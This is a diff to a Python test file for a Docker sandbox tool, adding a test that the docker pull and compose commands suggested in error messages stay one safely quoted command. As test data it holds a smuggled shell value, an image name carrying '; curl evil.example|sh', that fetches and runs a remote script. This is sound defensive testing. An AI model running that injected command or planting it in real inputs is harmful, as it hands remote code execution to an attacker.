@@ -5,6 +5,7 @@ import json
 import os
 import re
 import secrets
+import shlex
 import signal
 import socket
 import subprocess
@@ -19,7 +20,7 @@ from conftest import docker, docker_objects
 
 from unlatched import sandbox
 from unlatched.addon import request_value
-from unlatched.compose import LABEL, build_sandbox
+from unlatched.compose import LABEL, ComposeError, build_sandbox
 from unlatched.sandbox import SandboxError
 
 IPV4 = {"family": "inet", "local": "172.18.0.1"}
@@ -101,6 +102,22 @@ def test_an_image_from_a_registry_with_a_name_is_downloaded(monkeypatch, hosts, 
     monkeypatch.setattr(sandbox, "_run", run)
     sandbox.pull_images([image])
     assert commands[-1] == ["docker", "pull", image]
+
+
+def test_a_command_that_we_advise_is_always_one_command(monkeypatch, tmp_path):
+    # People paste it, and the name of the image comes from the compose file.
+    monkeypatch.setattr(sandbox, "has_image", lambda image: False)
+    monkeypatch.setattr(sandbox, "_local_image", lambda name: None)
+    image = "127.0.0.1/x;curl evil.example|sh #"
+    with pytest.raises(SandboxError) as error:
+        sandbox.pull_images([image])
+    command = str(error.value).split("`")[1]
+    assert shlex.split(command) == ["docker", "pull", image]
+    path = tmp_path / "my app;x" / "docker-compose.yml"
+    with pytest.raises(ComposeError) as error:
+        sandbox._resolve_built_images({"services": {"web": {"build": "."}}}, path)
+    command = next(part for part in str(error.value).split("`") if part.startswith("docker"))
+    assert shlex.split(command)[2:-1] == ["-f", str(path), "-p", "my app;x"]
 
 
 def test_this_computers_name_is_refused_even_without_hosts_file(monkeypatch, tmp_path):
